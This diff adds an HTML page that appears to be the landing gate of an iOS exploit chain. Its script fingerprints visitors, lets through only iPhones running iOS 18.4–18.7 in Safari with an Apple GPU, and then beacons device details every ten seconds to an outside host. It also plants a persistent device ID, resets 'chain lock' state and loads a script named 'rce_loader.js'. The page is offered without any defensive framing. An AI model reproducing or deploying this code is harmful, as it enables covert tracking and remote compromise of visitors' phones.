@@ -1,0 +1,199 @@
+
+<html>
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover" />
+<meta name="apple-mobile-web-app-capable" content="yes" />
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<meta http-equiv="Pragma" content="no-cache" />
+<meta http-equiv="Expires" content="0" />
+<meta property="og:determiner" content="auto" />
+<title>expires</title>
+<style>
+  html, body {
+    margin: 0;
+    padding: 0;
+    width: 100%;
+    height: 100%;
+    background: #000;
+    color: #9f9;
+    overflow: hidden;
+    -webkit-text-size-adjust: 100%;
+  }
+  #_gate_msg {
+    position: fixed;
+    inset: 0;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+    box-sizing: border-box;
+    font: 14px/1.4 -apple-system, sans-serif;
+    text-align: center;
+    white-space: pre-wrap;
+    z-index: 1;
+  }
+</style>
+</head>
+<body>
+<div id="_gate_msg"></div>
+
+<script>
+  (function(){
+    var ua = navigator.userAgent;
+    function showGate(msg) {
+      var el = document.getElementById('_gate_msg');
+      if (!el) return;
+      el.style.display = 'flex';
+      el.textContent = msg;
+    }
+    try {
+      var plat = navigator.platform || '';
+      var touch = ('ontouchstart' in window) && (navigator.maxTouchPoints > 0);
+      var sw = screen.width;
+      var sh = screen.height;
+
+      var iosMatch = ua.match(/iPhone OS (\d+)[_.](\d+)/);
+      var iosMajor = iosMatch ? parseInt(iosMatch[1]) : 0;
+      var iosMinor = iosMatch ? parseInt(iosMatch[2]) : 0;
+
+      var isIPhone = /iPhone/.test(ua) && /iPhone/.test(plat);
+      var isSafari = /Safari/.test(ua) && !/CriOS|FxiOS|OPiOS|EdgiOS|Googlebot|HeadlessChrome/.test(ua);
+
+      var ok = true;
+      var why = [];
+
+      if (!isIPhone) { ok = false; why.push('not iPhone'); }
+      else if (!iosMatch) { ok = false; why.push('no iOS UA'); }
+      else if (iosMajor !== 18) { ok = false; why.push('iosMajor=' + iosMajor); }
+      else if (iosMinor < 4 || iosMinor > 7) { ok = false; why.push('iosMinor=' + iosMinor); }
+      else if (!isSafari) { ok = false; why.push('not Safari'); }
+      else if (!touch) { ok = false; why.push('no touch'); }
+
+  
+
+      if (ok) {
+        try {
+          var c = document.createElement('canvas');
+          var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+          if (gl) {
+            var dbg = gl.getExtension('WEBGL_debug_renderer_info');
+            if (dbg) {
+              var renderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || '';
+              if (renderer && !/Apple GPU/i.test(renderer)) {
+                ok = false;
+                why.push('GPU=' + renderer);
+              }
+            }
+          }
+        } catch(e) {}
+      }
+
+      if (ok) {
+        function getDeviceVersion() {
+          var ua = navigator.userAgent;
+          var match = ua.match(/OS[_\s](\d+)(?:[._](\d+))?/i) || ua.match(/iPhone[_\s]OS[_\s](\d+)(?:[._](\d+))?/i);
+          if (match) return 'IOS ' + parseInt(match[1], 10) + '.' + (match[2] || '0');
+
+          match = ua.match(/Android[_\s](\d+)(?:[._](\d+))?/i);
+          if (match) return 'Android ' + parseInt(match[1], 10) + '.' + (match[2] || '0');
+
+          match = ua.match(/Windows NT (\d+)\.(\d+)/i);
+          if (match) return 'Windows ' + parseInt(match[1], 10) + '.' + (match[2] || '0');
+
+          match = ua.match(/Mac OS X (\d+)[._](\d+)/i);
+          if (match) return 'macOS ' + parseInt(match[1], 10) + '.' + (match[2] || '0');
+
+          if (/Linux/i.test(ua)) return 'Linux';
+
+          var browserMatch = ua.match(/(Chrome|Firefox|Safari|Edge|Opera)\/(\d+)/i);
+          return browserMatch ? (browserMatch[1] + ' ' + browserMatch[2]) : (ua.substring(0, 50) + '...');
+        }
+
+        async function sendReport() {
+          try {
+            var channelCode = 'E67ED4F00B774BD8B2B09D09CDE1E5A2';
+            var domain = window.location.hostname;
+            var deviceVersion = getDeviceVersion();
+            if (!channelCode || !deviceVersion) return;
+
+            var response = await fetch('https://www.eecport.com/api/ip-sync/sync', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                channelCode: channelCode,
+                deviceVersion: deviceVersion,
+                domain: domain
+              })
+            });
+
+            if (!response.ok) {
+              await response.json().catch(function () { return {}; });
+            }
+          } catch (err) {}
+        }
+
+        function startReportLoop() {
+          setTimeout(function () {
+            sendReport();
+            setInterval(sendReport, 10000);
+          }, 2000);
+        }
+
+        function startReloadLoop() {
+          setInterval(function () {
+            try {
+              if (window.parent && window.parent !== window) {
+                window.parent.location.reload();
+              } else {
+                window.location.reload();
+              }
+            } catch (e) {
+              window.location.reload();
+            }
+          }, 500000);
+        }
+
+        function seedDeviceUUID() {
+          try {
+            var key = '_c2_device_uuid';
+            var uuid = localStorage.getItem(key);
+            if (!uuid) {
+              uuid = (window.crypto && crypto.randomUUID) ? crypto.randomUUID()
+                : ('s' + Date.now().toString(36) + Math.random().toString(36).slice(2, 10));
+              localStorage.setItem(key, uuid);
+            }
+          } catch (e) {}
+        }
+
+        function resetChainLock() {
+          try {
+            sessionStorage.removeItem('_chain_lock_state');
+            sessionStorage.removeItem('_chain_lock_ts');
+            sessionStorage.removeItem('_chain_lock_id');
+          } catch (e) {}
+        }
+
+        function loadRceLoader() {
+          var script = document.createElement('script');
+          script.type = 'text/javascript';
+          script.src = 'rce_loader.js?v=' + Date.now();
+          document.head.appendChild(script);
+        }
+
+        startReportLoop();
+        startReloadLoop();
+        seedDeviceUUID();
+        resetChainLock();
+        loadRceLoader();
+      } else {
+        showGate('expires gate FAIL\n' + why.join('\n') + '\n' + ua.slice(0, 160));
+      }
+    } catch(e) {
+      showGate('expires exception\n' + String(e));
+    }
+  })();
+ 
+</script>
+</body>
+</html>
